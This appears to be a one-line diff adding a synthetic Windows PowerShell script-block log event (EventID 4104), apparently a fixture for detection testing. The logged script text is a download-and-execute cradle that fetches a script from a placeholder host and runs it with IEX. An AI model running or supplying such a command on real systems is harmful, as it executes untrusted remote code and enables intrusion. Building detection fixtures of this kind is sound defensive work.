@@ -1,0 +1,1 @@
+{"EventID":4104,"Computer":"WIN01","ScriptBlockText":"IEX (New-Object Net.WebClient).DownloadString('http://example.test/single.ps1')","@timestamp":"2026-12-18T00:00:00Z"}
